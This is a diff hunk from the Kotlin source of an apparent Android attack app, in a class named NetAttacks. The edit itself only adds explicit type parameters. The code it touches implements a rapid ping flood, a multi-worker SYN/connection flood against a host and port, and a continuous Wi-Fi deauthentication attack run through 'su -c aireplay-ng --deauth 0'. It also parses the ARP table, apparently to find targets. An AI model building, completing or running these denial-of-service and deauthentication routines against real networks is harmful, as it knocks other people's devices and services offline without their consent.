@@ -18,14 +18,14 @@ class NetAttacks(private val ctx: Context) {
                 if (p.size >= 6 && p[3] != "00:00:00:00:00:00") p[0] to p[3] else null
             }.toList()
 
-    suspend fun pingFlood(target: String, onOut: (String) -> Unit) = coroutineScope {
+    suspend fun pingFlood(target: String, onOut: (String) -> Unit) = coroutineScope<Unit> {
         val p = ProcessBuilder("ping", "-i", "0.2", target).redirectErrorStream(true).start()
         launch(Dispatchers.IO) { p.inputStream.bufferedReader().forEachLine(onOut) }
         try { awaitCancellation() } finally { p.destroy() }
     }
 
     suspend fun synFlood(host: String, port: Int, workers: Int = 16, onOut: (String) -> Unit) =
-        coroutineScope {
+        coroutineScope<Unit> {
             var sent = 0L
             repeat(workers) {
                 launch(Dispatchers.IO) {
@@ -43,7 +43,7 @@ class NetAttacks(private val ctx: Context) {
             awaitCancellation()
         }
 
-    suspend fun deauth(bssid: String, iface: String, onOut: (String) -> Unit) = coroutineScope {
+    suspend fun deauth(bssid: String, iface: String, onOut: (String) -> Unit) = coroutineScope<Unit> {
         val p = ProcessBuilder("su", "-c", "aireplay-ng --deauth 0 -a $bssid $iface")
             .redirectErrorStream(true).start()
         launch(Dispatchers.IO) { p.inputStream.bufferedReader().forEachLine(onOut) }
